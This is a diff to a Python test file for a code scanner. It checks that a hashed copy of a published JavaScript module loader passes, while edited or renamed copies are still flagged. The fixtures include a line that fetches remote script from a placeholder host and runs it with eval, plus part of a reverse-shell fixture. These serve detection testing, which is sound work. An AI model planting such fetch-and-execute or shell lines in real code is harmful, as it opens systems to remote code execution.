@@ -161,3 +161,66 @@ def test_reverse_shell_in_code_beside_a_case_table_stays_reported(tmp_path):
         "os.dup2(_c.fileno(), 0)\n"
     )
     _fires(tmp_path, {"bench/run_cases.py": _GATE + code}, SOCKET_SHELL)
+
+
+# --- ST-NODE-FETCH-EXEC: an unmodified copy of a published module loader ----------------------
+NODE_FETCH_EXEC = "ST-NODE-FETCH-EXEC"
+# A stand-in for the published loader: the real one is recognized by the hash of its exact text,
+# so the tests put the hash of this text in the list and change copies of it.
+_LOADER = (
+    "'use strict';\n"
+    "// module loader, release 1\n"
+    "function load(url, done) {\n"
+    "  if (url.substring(0, self.origin.length) === self.origin) {\n"
+    "    fetch(url).then((r) => r.text()).then((t) => { new Function(t).call(self); done(); });\n"
+    "  }\n"
+    "}\n"
+)
+
+
+def _publish(monkeypatch, text: str) -> None:
+    import hashlib
+
+    from skilltotal.scanners import fetch_tunnel_launcher
+
+    digest = hashlib.sha256(text.encode("utf-8")).hexdigest()
+    monkeypatch.setattr(fetch_tunnel_launcher, "_PUBLISHED_LOADERS", frozenset({digest}),
+                        raising=False)
+
+
+@pytest.mark.parametrize("newline", ["\n", "\r\n"])
+def test_published_loader_copy_is_not_reported(tmp_path, monkeypatch, newline):
+    _publish(monkeypatch, _LOADER)
+    target = tmp_path / "ui" / "editor" / "vs" / "loader.js"
+    target.parent.mkdir(parents=True)
+    target.write_bytes(_LOADER.replace("\n", newline).encode("utf-8"))
+    report = analyze_directory(tmp_path, Component(name="x", type="package", source="x"))
+    assert NODE_FETCH_EXEC not in {f.id for f in report.findings}
+    assert any("Published code loader" in n.title for n in report.needs_review)
+
+
+@pytest.mark.parametrize("name, text", [
+    # one byte changed
+    ("ui/editor/vs/loader.js", _LOADER.replace("release 1", "release 2")),
+    # a line added at the end
+    ("ui/editor/vs/loader.js",
+     _LOADER + "fetch('https://cdn.example.invalid/x.js').then((r) => r.text()).then(eval);\n"),
+    # a line added at the start
+    ("ui/editor/vs/loader.js", "var extra = 1;\n" + _LOADER),
+    # the published text under another name
+    ("ui/editor/vs/boot.js", _LOADER),
+])
+def test_edited_or_renamed_loader_stays_reported(tmp_path, monkeypatch, name, text):
+    _publish(monkeypatch, _LOADER)
+    _fires(tmp_path, {name: text}, NODE_FETCH_EXEC)
+
+
+def test_loader_named_file_with_unknown_text_stays_reported(tmp_path):
+    _fires(tmp_path, {"ui/editor/vs/loader.js": _LOADER}, NODE_FETCH_EXEC)
+
+
+def test_the_published_loader_list_holds_sha256_digests():
+    from skilltotal.scanners import fetch_tunnel_launcher
+
+    digests = fetch_tunnel_launcher._PUBLISHED_LOADERS
+    assert digests and all(len(d) == 64 and int(d, 16) >= 0 for d in digests)
